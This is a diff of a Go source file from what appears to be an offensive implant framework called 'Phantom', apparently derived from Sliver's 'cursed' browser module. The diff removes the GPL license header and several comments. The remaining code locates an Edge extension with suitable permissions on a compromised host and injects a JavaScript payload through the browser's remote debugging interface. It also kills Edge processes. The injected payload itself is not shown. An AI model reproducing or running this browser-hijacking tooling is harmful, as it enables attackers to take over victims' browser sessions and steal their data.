@@ -1,22 +1,5 @@
 package cursed
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2022  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"context"
@@ -33,7 +16,6 @@ import (
 	"github.com/spf13/cobra"
 )
 
-// CursedChromeCmd - Execute a .NET assembly in-memory.
 func CursedEdgeCmd(cmd *cobra.Command, con *console.PhantomClient, args []string) {
 	session := con.ActiveTarget.GetSessionInteractive()
 	if session == nil {
@@ -66,8 +48,6 @@ func CursedEdgeCmd(cmd *cobra.Command, con *console.PhantomClient, args []string
 		con.PrintErrorf("%s\n", err)
 		return
 	}
-	// There is one alternative set of permissions that we can use if we don't find an extension
-	// with all the proper permissions.
 	if chromeExt == nil {
 		chromeExt, err = overlord.FindExtensionWithPermissions(curse, cursedChromePermissionsAlt)
 		if err != nil {
@@ -80,8 +60,6 @@ func CursedEdgeCmd(cmd *cobra.Command, con *console.PhantomClient, args []string
 		con.PrintInfof("Found viable Edge extension %s (%s)\n", console.StyleBold.Render(chromeExt.Title), chromeExt.ID)
 		con.PrintInfof("Injecting payload ... ")
 		cmd, _, _ := overlord.GetChromeContext(chromeExt.WebSocketDebuggerURL, curse)
-		// extCtxTimeout, cancel := context.WithTimeout(cmd, 10*time.Second)
-		// defer cancel()
 		_, err = overlord.ExecuteJS(cmd, chromeExt.WebSocketDebuggerURL, chromeExt.ID, string(payload))
 		if err != nil {
 			con.PrintErrorf("%s\n", err)
@@ -138,10 +116,10 @@ func avadaKedavraEdge(session *clientpb.Session, cmd *cobra.Command, con *consol
 
 func isEdgeProcess(executable string) bool {
 	edgeProcessNames := []string{
-		"msedge",         // Linux
-		"microsoft-edge", // Linux
-		"msedge.exe",     // Windows
-		"Microsoft Edge", // Darwin
+		"msedge",
+		"microsoft-edge",
+		"msedge.exe",
+		"Microsoft Edge",
 	}
 	for _, suffix := range edgeProcessNames {
 		if strings.HasSuffix(executable, suffix) {
